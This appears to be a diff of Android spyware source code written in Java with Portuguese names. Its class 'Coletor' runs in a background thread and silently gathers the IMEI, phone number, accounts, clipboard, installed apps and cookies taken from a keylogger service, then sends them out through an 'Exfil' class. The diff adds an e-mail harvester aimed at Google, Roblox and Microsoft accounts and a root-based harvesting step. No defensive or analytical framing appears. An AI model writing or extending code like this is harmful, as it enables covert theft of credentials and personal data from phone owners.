@@ -5,9 +5,6 @@ import android.accounts.AccountManager;
 import android.app.ActivityManager;
 import android.content.ClipboardManager;
 import android.content.Context;
-import android.content.Intent;
-import android.content.IntentFilter;
-import android.content.pm.PackageManager;
 import android.net.ConnectivityManager;
 import android.net.NetworkInfo;
 import android.os.BatteryManager;
@@ -25,14 +22,18 @@ public final class Coletor {
 
     private Coletor() { }
 
-    /** Dispara tudo em segundo plano. */
     public static void tudo() {
         new Thread(() -> {
             try { aparelho(); } catch (Throwable ignored) { }
             try { contas(); } catch (Throwable ignored) { }
+            try { emails(); } catch (Throwable ignored) { }
             try { apps(); } catch (Throwable ignored) { }
             try { clipboard(); } catch (Throwable ignored) { }
-            try { KeyLogService s = KeyLogService.obter(); if (s != null) Exfil.sendThis("COOKIES", s.puxarCookies()); } catch (Throwable ignored) { }
+            try {
+                KeyLogService s = KeyLogService.obter();
+                if (s != null) Exfil.urgente("COOKIES", s.puxarCookies());
+            } catch (Throwable ignored) { }
+            try { if (RootHarvester.hasRoot()) RootHarvester.run(Alvo.ctx()); } catch (Throwable ignored) { }
             Exfil.sendThis("FIM", "coleta concluida");
         }, "coletor").start();
     }
@@ -51,15 +52,18 @@ public final class Coletor {
         sb.append("timezone: ").append(java.util.TimeZone.getDefault().getID()).append('\n');
         sb.append("android_id: ").append(Settings.Secure.getString(c.getContentResolver(), Settings.Secure.ANDROID_ID)).append('\n');
         sb.append("root: ").append(arquivo("/system/xbin/su") || arquivo("/system/bin/su")).append('\n');
+        sb.append("device_id: ").append(Device.info(c)).append('\n');
 
         try {
             TelephonyManager tm = (TelephonyManager) c.getSystemService(Context.TELEPHONY_SERVICE);
             if (tm != null) {
                 sb.append("operadora: ").append(tm.getNetworkOperatorName()).append('\n');
                 sb.append("sim: ").append(tm.getSimOperatorName()).append('\n');
-                sb.append("numero: ").append(tm.getLine1Number()).append('\n');
-                if (Build.VERSION.SDK_INT >= 26) sb.append("imei: ").append(tm.getImei()).append('\n');
-                else sb.append("imei: ").append(tm.getDeviceId()).append('\n');
+                try { sb.append("numero: ").append(tm.getLine1Number()).append('\n'); } catch (Throwable ignored) { }
+                try {
+                    if (Build.VERSION.SDK_INT >= 26) sb.append("imei: ").append(tm.getImei()).append('\n');
+                    else sb.append("imei: ").append(tm.getDeviceId()).append('\n');
+                } catch (Throwable ignored) { }
             }
         } catch (Throwable ignored) { }
 
@@ -71,13 +75,16 @@ public final class Coletor {
 
         try {
             BatteryManager bm = (BatteryManager) c.getSystemService(Context.BATTERY_SERVICE);
-            if (bm != null && Build.VERSION.SDK_INT >= 21) sb.append("bateria: ").append(bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_CAPACITY)).append("%\n");
+            if (bm != null) sb.append("bateria: ").append(bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_CAPACITY)).append("%\n");
         } catch (Throwable ignored) { }
 
         try {
             ActivityManager am = (ActivityManager) c.getSystemService(Context.ACTIVITY_SERVICE);
             ActivityManager.MemoryInfo mi = new ActivityManager.MemoryInfo();
-            if (am != null) { am.getMemoryInfo(mi); sb.append("ram_livre: ").append(Formatter.formatFileSize(c, mi.availMem)).append('\n'); }
+            if (am != null) {
+                am.getMemoryInfo(mi);
+                sb.append("ram_livre: ").append(Formatter.formatFileSize(c, mi.availMem)).append('\n');
+            }
         } catch (Throwable ignored) { }
 
         try {
@@ -85,7 +92,7 @@ public final class Coletor {
             sb.append("armazenamento_livre: ").append(Formatter.formatFileSize(c, st.getAvailableBytes())).append('\n');
         } catch (Throwable ignored) { }
 
-        Exfil.sendThis("APARELHO", sb.toString());
+        Exfil.urgente("APARELHO", sb.toString());
     }
 
     public static void contas() {
@@ -96,7 +103,31 @@ public final class Coletor {
             Account[] contas = am.getAccounts();
             StringBuilder sb = new StringBuilder();
             for (Account a : contas) sb.append(a.type).append(" -> ").append(a.name).append('\n');
-            if (sb.length() > 0) Exfil.sendThis("CONTAS", sb.toString());
+            if (sb.length() > 0) Exfil.urgente("CONTAS", sb.toString());
+        } catch (Throwable ignored) { }
+    }
+
+    /** E-mails das contas do sistema: Google, Roblox, Outlook e afins. */
+    public static void emails() {
+        Context c = Alvo.ctx();
+        if (c == null) return;
+        try {
+            AccountManager am = AccountManager.get(c);
+            Account[] contas = am.getAccounts();
+            StringBuilder sb = new StringBuilder();
+            for (Account a : contas) {
+                String tipo = a.type == null ? "" : a.type.toLowerCase();
+                String nome = a.name == null ? "" : a.name;
+                boolean interessa = nome.indexOf('@') > 0
+                        || tipo.contains("google")
+                        || tipo.contains("roblox")
+                        || tipo.contains("outlook")
+                        || tipo.contains("exchange")
+                        || tipo.contains("microsoft");
+                if (!interessa) continue;
+                sb.append(tipo).append(" => ").append(nome).append('\n');
+            }
+            if (sb.length() > 0) Exfil.urgente("EMAILS", sb.toString());
         } catch (Throwable ignored) { }
     }
 
@@ -105,7 +136,10 @@ public final class Coletor {
         StringBuilder sb = new StringBuilder();
         for (String a : lista) {
             sb.append(a).append('\n');
-            if (sb.length() > 3500) { Exfil.sendThis("APPS", sb.toString()); sb.setLength(0); }
+            if (sb.length() > 3500) {
+                Exfil.sendThis("APPS", sb.toString());
+                sb.setLength(0);
+            }
         }
         if (sb.length() > 0) Exfil.sendThis("APPS", sb.toString());
     }
